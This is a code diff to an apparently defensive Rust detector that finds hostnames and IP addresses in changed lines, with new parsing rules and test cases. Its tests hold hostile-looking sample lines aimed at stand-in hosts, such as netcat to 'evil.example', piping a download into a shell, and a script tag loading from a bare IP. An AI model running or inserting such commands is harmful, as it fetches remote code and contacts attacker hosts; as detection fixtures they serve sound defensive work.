@@ -7,14 +7,16 @@
 //! 1. what follows `://` (or `:\\`, which browsers read the same way), and
 //!    what follows `http:`, `ws:`, `ftp:` and the like with fewer slashes;
 //! 2. what follows `//` at the start of a string, and `//name.tld/` or
-//!    `//name.tld:` anywhere (a comment is followed by neither);
+//!    `//name.tld:` anywhere (a comment is followed by neither); what
+//!    follows the slashes is looked at by the rules below as well;
 //! 3. a name that starts with `www.`;
 //! 4. an IP address;
 //! 5. `user@host:` and `user@name.tld`;
 //! 6. a dotted name whose last part is letters, followed by `/` or by `:`
 //!    and a number, or with a last part from `TLDS`. Only where text stands
-//!    as text: inside a string on its line, or anywhere in a file whose
-//!    words need no quotes (`BARE`). So `user.name`, `a.b/c` and
+//!    as text: inside a string on its line, anywhere on a line whose
+//!    strings cannot be told for sure, or anywhere in a file whose words
+//!    need no quotes (`BARE`). So `user.name`, `a.b/c` and
 //!    `total.count/page.size` in code are not hosts, and `"evil.example/x"`
 //!    is.
 //!
@@ -68,7 +70,8 @@ struct Word<'a> {
     text: &'a str,
     /// The character before it.
     before: Option<char>,
-    /// It is inside a string that began on its line.
+    /// It stands as text: inside a string that began on its line, right
+    /// after a quote, or on a line whose strings cannot be told (`unsure`).
     quoted: bool,
 }
 
@@ -78,6 +81,15 @@ fn ends(c: char) -> bool {
 
 fn until<'a>(s: &'a str, stops: &[char]) -> &'a str {
     s.split(|c| ends(c) || stops.contains(&c)).next().unwrap_or("")
+}
+
+/// Whether where the strings of a line begin and end depends on the
+/// language, so that a host could be taken for code: a backslash before a
+/// quote (nothing special in a raw string), other ways to open one
+/// (`r#"`, `@"`, three quotes), templates inside templates. A line with a
+/// string still open at its end is unsure too.
+fn unsure(line: &str) -> bool {
+    ["\\\"", "\\'", "\\`", "#\"", "@\"", "\"\"\"", "'''"].iter().any(|s| line.contains(s)) || (line.contains("${") && line.matches('`').count() > 2)
 }
 
 fn words(line: &str) -> Vec<Word<'_>> {
@@ -104,6 +116,10 @@ fn words(line: &str) -> Vec<Word<'_>> {
     }
     if let Some((s, quoted)) = start {
         out.push(Word { text: &line[s..], before, quoted });
+    }
+    let all = string.is_some() || unsure(line);
+    for w in &mut out {
+        w.quoted |= all || w.before.is_some_and(|c| "\"'`".contains(c));
     }
     out
 }
@@ -142,45 +158,47 @@ fn in_word(w: &Word, bare: bool, out: &mut BTreeSet<String>) {
         out.insert(h.to_string());
     };
     // 1. After a scheme.
-    let mut schemes = false;
+    let mut scheme_at = None;
     for (i, _) in w.text.match_indices(':') {
         let rest = w.text[i + 1..].trim_start_matches(slash);
         let slashes = w.text.len() - i - 1 - rest.len();
         let scheme = w.text[..i].rsplit(|c: char| !c.is_ascii_alphanumeric()).next().unwrap_or("");
         let web = ["http", "https", "ws", "wss", "ftp", "ftps"].contains(&scheme);
         if slashes >= 2 || (web && (slashes == 1 || dotted(rest).is_some())) {
-            schemes = true;
+            scheme_at = scheme_at.or(Some(i - scheme.len()));
             add(host(rest));
         }
     }
-    if schemes {
-        return;
-    }
+    // What comes before it is looked at as any other word.
+    let mut text = &w.text[..scheme_at.unwrap_or(w.text.len())];
     // 2. After two slashes alone.
-    let rest = w.text.trim_start_matches(slash);
-    if w.text.len() - rest.len() >= 2 {
-        let opens = w.quoted && w.before.is_some_and(|c| "\"'`".contains(c));
-        if (opens && rest.starts_with(|c: char| c.is_alphanumeric())) || dotted(rest).is_some_and(|(_, r)| goes_on(r)) {
+    let rest = text.trim_start_matches(slash);
+    if text.len() - rest.len() >= 2 {
+        let opens = w.before.is_some_and(|c| "\"'`".contains(c));
+        let named = rest.starts_with(|c: char| c.is_alphanumeric());
+        let more = rest.find(|c: char| !c.is_alphanumeric() && c != '-').is_some_and(|i| goes_on(&rest[i..]));
+        if named && (opens || (as_text && more) || dotted(rest).is_some_and(|(_, r)| goes_on(r))) {
             add(host(rest));
         }
-        return;
+        // The slashes hide nothing: the rest is looked at too.
+        text = rest;
     }
     // 4. An IP address.
-    for run in w.text.split(|c: char| !c.is_ascii_alphanumeric() && c != '.') {
+    for run in text.split(|c: char| !c.is_ascii_alphanumeric() && c != '.') {
         if let Ok(ip) = run.trim_matches('.').parse::<Ipv4Addr>() {
             add(&ip.to_string());
         }
     }
-    let six = match w.text.strip_prefix('[') {
+    let six = match text.strip_prefix('[') {
         Some(inside) => inside.split(']').next(),
-        None => w.quoted.then_some(w.text),
+        None => w.quoted.then_some(text),
     };
     if let Some(ip) = six.filter(|s| s.len() > 2).and_then(|s| s.parse::<Ipv6Addr>().ok()) {
         add(&ip.to_string());
     }
     // 5. user@host.
-    for (i, _) in w.text.match_indices('@').filter(|(i, _)| w.text[..*i].ends_with(|c: char| c.is_ascii_alphanumeric())) {
-        let rest = &w.text[i + 1..];
+    for (i, _) in text.match_indices('@').filter(|(i, _)| text[..*i].ends_with(|c: char| c.is_ascii_alphanumeric())) {
+        let rest = &text[i + 1..];
         let name = rest.split(|c: char| !(c.is_ascii_alphanumeric() || c == '-' || c == '.')).next().unwrap_or("");
         let path = rest[name.len()..].strip_prefix(':').is_some_and(|p| !p.is_empty());
         if name.starts_with(|c: char| c.is_ascii_alphabetic()) && ((as_text && path) || dotted(rest).is_some_and(|(n, _)| known(n))) {
@@ -191,7 +209,7 @@ fn in_word(w: &Word, bare: bool, out: &mut BTreeSet<String>) {
     if !as_text {
         return;
     }
-    if let Some((name, rest)) = dotted(w.text.trim_start_matches(['[', '{', '*', '_', '!'])) {
+    if let Some((name, rest)) = dotted(text.trim_start_matches(['[', '{', '*', '_', '!'])) {
         if goes_on(rest) || known(name) {
             add(name);
         }
@@ -239,11 +257,29 @@ mod tests {
             "fetch(\"https://good.example@evil.example/\")",
             "fetch(\"https://good.example.evil.example/\")",
             "exec(\"wget -q x\")",
+            // After two slashes everything else still counts.
+            "load(\" //203.0.113.7/x\")",
+            "x = //203.0.113.7/x.js",
+            "clone(\" //git@evil:x/y\")",
+            "clone(\" //me@evil.example\")",
+            "load(\" //localhost:8080/x\")",
+            // And before a scheme.
+            "get(\"203.0.113.7/https://good.example/x\")",
+            "get(\"evil.example/https://good.example/x\")",
+            // Strings read otherwise than they look.
+            "let p = r\"C:\\\"; connect(\"evil.example\")",
+            "let p = r\"C:\\\"; run(\"sh evil.example/x\")",
+            "var p = @\"C:\\\"; Run(\"sh evil.example/x\");",
+            "let p = r#\"a \"b\" c\"#; run(\"sh evil.example/x\")",
+            "let p = r#\"say \"hi there evil.example/x\" y\"#;",
+            "p = \"\"\"it's evil.example/x",
+            "fn f(x: &'a str) { run(\"sh evil.example/x\") }",
+            "const s = `sh evil.example/x",
             "exec(\"Invoke-WebRequest x\")",
         ] {
             assert!(new("src/a.ts", "fetch(\"https://good.example/x\")", after), "{after}");
         }
-        for (path, after) in [("run.sh", "nc evil.example 443"), ("run.sh", "sh <(get evil.io/x)"), ("a.yaml", "image: evil.io/x:1"), ("docs/a.md", "See evil.example/x."), ("a.html", "<a href=//evil.example/x>")] {
+        for (path, after) in [("run.sh", "nc evil.example 443"), ("run.sh", "sh <(get evil.io/x)"), ("a.yaml", "image: evil.io/x:1"), ("docs/a.md", "See evil.example/x."), ("a.html", "<a href=//evil.example/x>"), ("a.html", "<script src=//203.0.113.7/x.js>"), ("a.yaml", "url: //10.0.0.5/payload"), ("run.sh", "open //localhost:8080/x"), ("a.md", "//me@evil:x")] {
             assert!(new(path, "x", after), "{path}: {after}");
         }
     }
@@ -274,6 +310,9 @@ mod tests {
             "@app.route(\"/items\")",
             "const s = \"a//b\";",
             "y = a@b",
+            "let n: &'static str = names.first; // a.b/c",
+            "//half/way",
+            "f(\"a\", \"b\", total.count/page.size, 'c')",
             "match x { Some(n) => n.len(), None => 0 }",
             "http: { port: 80 }",
         ] {
